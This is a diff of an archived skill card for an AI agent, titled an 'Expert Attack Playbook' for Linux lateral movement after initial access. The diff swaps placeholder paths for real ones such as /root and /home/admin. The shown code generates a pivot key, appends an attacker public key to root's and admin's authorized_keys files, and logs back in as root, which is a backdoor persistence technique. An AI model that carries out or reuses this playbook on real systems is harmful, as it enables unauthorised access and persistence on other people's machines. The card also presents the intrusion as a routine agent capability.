@@ -5,9 +5,9 @@ description: >-
   Linux lateral movement playbook. Use after gaining initial access to pivot across Linux hosts via SSH hijacking, credential harvesting, internal pivoting, D-Bus exploitation, sudo token reuse, and shared filesystem abuse.
 ---
 
-<!-- archived from <DSH_HOME>/skills/security/linux-lateral-movement/SKILL.md on 2026-10-21 -->
+<!-- archived from /root/.hermes/skills/security/linux-lateral-movement/SKILL.md on 2026-10-21 -->
 
-> 归档卡：原目录 `<DSH_HOME>/skills/security/linux-lateral-movement`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('<DSH_HOME>/skills/security/linux-lateral-movement/…')`，不要相对 `references/legacy/` 解析。
+> 归档卡：原目录 `/root/.hermes/skills/security/linux-lateral-movement`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/linux-lateral-movement/…')`，不要相对 `references/legacy/` 解析。
 
 # SKILL: Linux Lateral Movement — Expert Attack Playbook
 
@@ -107,7 +107,7 @@ ssh-keygen -t ed25519 -f /tmp/pivot_key -N ""
 
 # Inject public key (on compromised host)
 echo "ssh-ed25519 AAAA...attacker_pubkey..." >> /root/.ssh/authorized_keys
-echo "ssh-ed25519 AAAA...attacker_pubkey..." >> <WORKDIR>/.ssh/authorized_keys
+echo "ssh-ed25519 AAAA...attacker_pubkey..." >> /home/admin/.ssh/authorized_keys
 
 # SSH back in with our key
 ssh -i /tmp/pivot_key root@target
